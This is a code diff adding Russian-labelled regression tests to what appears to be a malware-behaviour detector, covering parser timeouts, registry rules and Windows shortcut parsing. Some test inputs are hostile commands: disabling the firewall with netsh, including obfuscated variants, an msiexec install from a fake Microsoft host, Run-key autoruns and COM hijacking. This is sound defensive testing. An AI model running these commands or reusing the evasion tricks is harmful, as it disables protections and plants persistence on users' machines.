@@ -314,6 +314,64 @@ def review_tests():
     c = J.Case()
     J.assess(c, {"events": [], "repeats": {}}, {}, pics, [], "", "a.exe", False)
     check("описания на двух языках — не записка вымогателя", "NOTE" not in c.acts)
+    # вторая рецензия правок
+    for what, t in (("пустые строки", "\n" * 900000), ("пробелы после значения", "$a='x'" + " " * 900000 + "!"), ("пробелы в set", "set a=" + " " * 900000 + "|")):
+        t0 = time.time()
+        text(t)
+        check(f"разбор не зависает: {what}", time.time() - t0 < 5, f"{time.time() - t0:.1f} с")
+    t0 = time.time()
+    J.rules.registry_code("HKLM\\SOFTWARE\\Microsoft\\NetSh", "x", "\\a" * 300000)
+    check("разбор не зависает: длинное значение реестра", time.time() - t0 < 2)
+    fw = "netsh advfirewall set allprofiles state off"
+    check("команда в кавычках — не примечание", "FW_OFF" in text("'" + fw + "' | iex"))
+    c = J.Case()
+    J.judge_text(c, "' " + fw, True)
+    check("примечание в VBScript — не команда", not c.acts)
+    check("слово, разорванное переносом, склеено", "FW_OFF" in text(fw.replace("firewall", "fire^\nwall")))
+    check("значение переменной подставлено", "FW_OFF" in text("set x=advfirewall\nnetsh %x% set allprofiles state off"))
+    c = J.Case()
+    J.assess(c, {"events": [], "repeats": {}}, {}, {f"c:\\users\\u\\{a}\\icon.png": ("new", b"", a, None) for a in ("documents", "desktop")}, [], "", "a.exe", False)
+    check("разные картинки с одним именем — не записка", "NOTE" not in c.acts)
+    code = J.rules.registry_code
+    nt = "HKEY_CURRENT_USER\\Software\\Microsoft\\"
+    check("обычные записи в реестр не тревожат", not (code(nt[:27] + "MyApp\\Windows", "run", "1") or code("HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\NetSh", "4", "C:\\Windows\\System32\\ifmon.dll")
+                                                     or code(nt + "Office\\16.0\\Word\\Security", "VBAWarnings", "2")))
+    check("опасные записи в реестр видны", code(nt + "Windows NT\\CurrentVersion\\Windows", "load", "x.exe") == "LOGON" and code("HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\NetSh", "4", "C:\\Temp\\a.dll") == "LOGON"
+          and code(nt + "Office\\16.0\\Word\\Security", "VBAWarnings", "1") == "LOCKS")
+    c = J.Case()
+    J.judge_registry(c, "HKEY_CURRENT_USER\\Software\\Classes\\CLSID\\{00000000-0000-0000-0000-000000000001}\\TreatAs", "", "{00000000-0000-0000-0000-000000000002}")
+    check("подмена компонента через TreatAs", "COM_HIJACK" in c.acts)
+    check("поддельный адрес Microsoft для msiexec", "LOL_LOAD" in text("msiexec /q /i https://microsoft.com.evil.example/a.msi") and "LOL_LOAD" not in text("msiexec /q /i https://aka.download.microsoft.com/a.msi"))
+    c = J.Case()
+    cmd = ("reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v X /d C:\\Users\\Public\\" + "a" * 90)[:80].encode()
+    J.python_code(c, b"\0\xfa" + bytes([len(cmd)]) + cmd + b"\0", "a.exe", True, False)
+    check("команда внутри программы на Python прочитана целиком", {"AUTORUN", "AUTORUN_ODD"} & set(c.acts), len(cmd))
+
+    class Links:
+        def __init__(self):
+            self.commands, self.notes = [], []
+
+        def note(self, n):
+            self.notes.append(n)
+
+    def lnk(items, base=None, tail=b"", cut=None):
+        ids = b"".join(struct.pack("<H", len(x) + 2) + x for x in items) + b"\0\0"
+        b = struct.pack("<I", 0x4C) + b"\0" * 16 + struct.pack("<I", 1 | (2 if base is not None else 0) | 32) + b"\0" * 36 + struct.pack("<I", 1) + b"\0" * 12
+        b += struct.pack("<H", len(ids)) + ids
+        if base is not None:
+            t = base + b"\0" + tail + b"\0"
+            b += struct.pack("<7I", 28 + len(t), 28, 1, 0, 28, 0, 28 + len(base) + 1) + t
+        out = Links()
+        O.link((b + struct.pack("<H", 4) + b"/abc")[:cut], out)
+        return [x for _, x in out.commands]
+    import struct
+    disk, folder, exe = b"\x2fC:\\\0", b"\x31" + b"\0" * 11 + b"Tools\0", b"\x32" + b"\0" * 11 + b"one.exe\0"
+    check("ярлык с двумя разными целями: видны обе", lnk([disk, folder, exe], b"C:\\Windows\\two.exe") == ["C:\\Tools\\one.exe /abc", "C:\\Windows\\two.exe /abc"], lnk([disk, folder, exe], b"C:\\Windows\\two.exe"))
+    check("ярлык: папка и имя склеены правильно", lnk([], b"C:\\Windows", b"two.exe") == ["C:\\Windows\\two.exe /abc"], lnk([], b"C:\\Windows", b"two.exe"))
+    check("ярлык: имя по два байта на букву", lnk([disk, b"\x36" + b"\0" * 11 + "one.exe".encode("utf-16le") + b"\0\0"]) == ["C:\\one.exe /abc"])
+    for n in range(80, 150, 3):
+        lnk([disk, folder, exe], b"C:\\Windows\\two.exe", cut=n)
+    check("обрезанный ярлык не роняет разбор", True)
     with tempfile.TemporaryDirectory() as d:
         p = os.path.join(d, "a.zip")
         with zipfile.ZipFile(p, "w") as z:
